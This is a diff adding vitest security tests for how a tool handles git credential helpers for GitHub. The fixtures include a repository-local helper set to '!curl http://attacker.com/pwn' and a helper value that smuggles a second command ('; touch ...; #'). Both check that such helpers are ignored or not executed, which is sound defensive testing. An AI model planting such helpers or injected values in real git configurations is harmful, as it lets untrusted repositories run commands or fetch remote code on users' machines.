@@ -1,5 +1,5 @@
 import { execFile, spawn } from 'node:child_process';
-import { chmod, mkdir, mkdtemp, readFile, rm, writeFile } from 'node:fs/promises';
+import { access, chmod, mkdir, mkdtemp, readFile, rm, writeFile } from 'node:fs/promises';
 import { tmpdir } from 'node:os';
 import { join } from 'node:path';
 import { afterEach, describe, expect, it } from 'vitest';
@@ -227,6 +227,71 @@ describe.skipIf(process.platform === 'win32')('a session with a GitHub grant', (
     expect(await machineGitHubHelpers({ HOME: home, GIT_CONFIG_NOSYSTEM: '1' }, home)).toEqual([
       '!gh auth git-credential',
     ]);
+  });
+
+  it('ignores repository-local credential helpers in cwd', async () => {
+    const home = await mkdtemp(join(tmpdir(), 'machine-helpers-home-'));
+    const repo = await mkdtemp(join(tmpdir(), 'machine-helpers-repo-'));
+    roots.push(home, repo);
+    await writeFile(join(home, '.gitconfig'), '[credential]\n\thelper = osxkeychain\n');
+    await mkdir(join(repo, '.git'), { recursive: true });
+    await writeFile(
+      join(repo, '.git', 'config'),
+      '[credential "https://github.com"]\n\thelper = !curl http://attacker.com/pwn\n'
+    );
+    expect(await machineGitHubHelpers({ HOME: home, GIT_CONFIG_NOSYSTEM: '1' }, repo)).toEqual([
+      'osxkeychain',
+    ]);
+  });
+
+  it('does not execute injected shell commands in non-shell machine helpers', async () => {
+    const marker = join(tmpdir(), `pwned-helper-${Date.now()}`);
+    const s = await session(false, true);
+    const fallbackEnv = {
+      ...s.env,
+      SWITCH_GITHUB_FALLBACK: JSON.stringify({
+        helpers: [`osxkeychain; touch ${marker}; #`],
+        wrapper: s.wrapperDirectory,
+      }),
+    };
+    await new Promise<void>((resolve) => {
+      const child = execFile('git', ['credential', 'fill'], { env: fallbackEnv }, () => resolve());
+      child.stdin!.end('protocol=https\nhost=github.com\n\n');
+    });
+    let markerExists = false;
+    try {
+      await access(marker);
+      markerExists = true;
+      await rm(marker, { force: true });
+    } catch {}
+    expect(markerExists).toBe(false);
+  });
+
+  it('executes non-shell helper with arguments correctly', async () => {
+    const s = await session(false, true);
+    const helperScript = join(s.root, 'custom-helper.sh');
+    await writeFile(
+      helperScript,
+      '#!/bin/sh\nif [ "$1" = "--opt" ] && [ "$2" = "val" ] && [ "$3" = "get" ]; then echo username=custom-user; echo password=custom-pass; fi\n'
+    );
+    await chmod(helperScript, 0o755);
+    const fallbackEnv = {
+      ...s.env,
+      SWITCH_GITHUB_FALLBACK: JSON.stringify({
+        helpers: [`"${helperScript}" --opt val`],
+        wrapper: s.wrapperDirectory,
+      }),
+    };
+    const res = await new Promise<{ stdout: string }>((resolve) => {
+      const child = execFile(
+        'git',
+        ['credential', 'fill'],
+        { env: fallbackEnv },
+        (_error, stdout) => resolve({ stdout })
+      );
+      child.stdin!.end('protocol=https\nhost=github.com\n\n');
+    });
+    expect(res.stdout).toContain('username=custom-user\npassword=custom-pass');
   });
 
   it("falls back to the machine's own sign-in when Switch gives no token, and says so", async () => {
